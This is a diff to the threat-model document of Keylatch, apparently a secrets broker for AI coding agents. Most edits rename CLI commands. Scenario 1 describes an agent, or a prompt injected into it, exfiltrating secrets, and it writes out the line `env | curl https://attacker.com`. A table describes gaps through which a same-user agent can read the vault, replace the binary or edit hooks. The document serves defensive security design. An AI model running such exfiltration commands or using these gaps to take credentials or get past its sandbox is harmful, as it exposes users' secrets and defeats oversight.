@@ -57,7 +57,7 @@ determined same-user process.
   keyring or wraps the key under a passphrase typed on a terminal, and fails
   rather than writing a plaintext file. No flag and no environment variable can
   change that; only `allow_insecure_file_kek` in the operator's own config file
-  can. Existing plaintext keys move with `keylatch keys rewrap`, which proves the
+  can. Existing plaintext keys move with `keylatch config keys rotate`, which proves the
   new key before deleting the old one.
   Tests:
   [`TestBootstrapNeverWritesPlaintextKEK`](../../internal/bootstrap/kek_storage_test.go),
@@ -82,7 +82,6 @@ determined same-user process.
   route restrictions, and an edited token store cannot relax it.
   Tests:
   [`TestClassifyKinds`](../../internal/callerkind/callerkind_test.go),
-  [`TestMintIgnoresInvocationIDVariable`](../../internal/cli/mint_cmd_test.go),
   [`TestRunTokenCarriesCallerKind`](../../internal/runner/enforce_dispatch_test.go),
   [`TestStoreEditCannotRelaxAnAgentToken`](../../internal/gateway/token/caller_kind_test.go).
 - **Privileged commands need a human.** `backup`, `grant create` and `revoke`,
@@ -146,7 +145,7 @@ determined same-user process.
 
 ## Scenario 1 — Exfiltration via tool call
 
-An agent, or a prompt injected into its context, runs `keylatch mint`,
+An agent, or a prompt injected into its context, runs `keylatch run`,
 `env | curl https://attacker.com`, or reads `~/.keylatch/`.
 
 Keylatch:
@@ -171,7 +170,7 @@ Keylatch never accepts a credential value as a positional argument: `connect`
 prompts on stdin or reads a `--provider-ref`; stored credentials are encrypted at
 rest; the audit log records that a credential was used, never its value.
 
-Gap: a value exported or pasted into the shell before `keylatch connect` is in
+Gap: a value exported or pasted into the shell before `keylatch connection add` is in
 the history. Use the interactive prompt or `--provider-ref`.
 
 ## Scenario 3 — Malicious provider template
@@ -182,7 +181,7 @@ A community template carries a malicious `injection_rules` entry, an overridden
 Templates are validated against a strict JSON Schema on load and unknown fields are
 rejected; `storage_path_tpl` is confined to the `~/.keylatch/` namespace;
 `allowed_command_prefixes` is enforced for every `run`; community templates load
-only from the local provider directory (`keylatch registry reload`) and CI validates
+only from the local provider directory (`go test ./internal/cmd/regvalidate`) and CI validates
 every embedded template.
 
 Gap: user-installed community templates are not signed, so a well-formed but
@@ -235,9 +234,9 @@ The guarantee depends on what contains the agent.
 
 | Deployment | The agent runs in its harness sandbox | The agent has an unrestricted shell as the same user |
 |---|---|---|
-| **Same-user install** | **Partial for gateway and typed-call use.** Values injected through the gateway or a typed call stay out of the child's environment and output. Keylatch installs no `denyRead`, and the Claude Code sandbox reads everywhere by default, so a sandboxed agent can read Keylatch state unless the harness denies it; `keylatch call` and `keylatch run` read the vault in-process, so denying that path breaks them. Remaining risk: misuse of capabilities the agent was granted. This holds only while Keylatch is not excluded from the sandbox. | **Not a boundary.** A same-user process can read same-user files and the unlocked OS keystore, can attach to processes where `ptrace` is permitted, and can replace the `keylatch` binary or edit hooks. Keylatch makes this a deliberate, detectable attack: detection tightens decisions, canaries flag exfiltration and the audit log records use. |
+| **Same-user install** | **Partial for gateway and typed-call use.** Values injected through the gateway or a typed call stay out of the child's environment and output. Keylatch installs no `denyRead`, and the Claude Code sandbox reads everywhere by default, so a sandboxed agent can read Keylatch state unless the harness denies it; `keylatch run --action` and `keylatch run` read the vault in-process, so denying that path breaks them. Remaining risk: misuse of capabilities the agent was granted. This holds only while Keylatch is not excluded from the sandbox. | **Not a boundary.** A same-user process can read same-user files and the unlocked OS keystore, can attach to processes where `ptrace` is permitted, and can replace the `keylatch` binary or edit hooks. Keylatch makes this a deliberate, detectable attack: detection tightens decisions, canaries flag exfiltration and the audit log records use. |
 
-Recommended setup today: keep the harness sandbox on, do not exclude `keylatch` from it (`keylatch doctor` checks this for Claude Code), use `keylatch call` and gateway runtimes for agents, install the exfiltration guard and enable canaries. Keylatch state stays readable to a sandboxed agent unless the harness denies it, so treat the sandbox as limiting what the agent can do, not as hiding the vault.
+Recommended setup today: keep the harness sandbox on, do not exclude `keylatch` from it (`keylatch doctor` checks this for Claude Code), use `keylatch run --action` and gateway runtimes for agents, install the exfiltration guard and enable canaries. Keylatch state stays readable to a sandboxed agent unless the harness denies it, so treat the sandbox as limiting what the agent can do, not as hiding the vault.
 
 ## What Keylatch does NOT defend against
 
@@ -254,7 +253,7 @@ Recommended setup today: keep the harness sandbox on, do not exclude `keylatch` 
 
 ## Security model summary
 
-Keylatch enforces five runtime invariants (see `keylatch security`):
+Keylatch enforces five runtime invariants (see `keylatch help security`):
 
 - Agents use secrets only through brokered actions, with the protection stated per mode above
 - Every secret use is logged
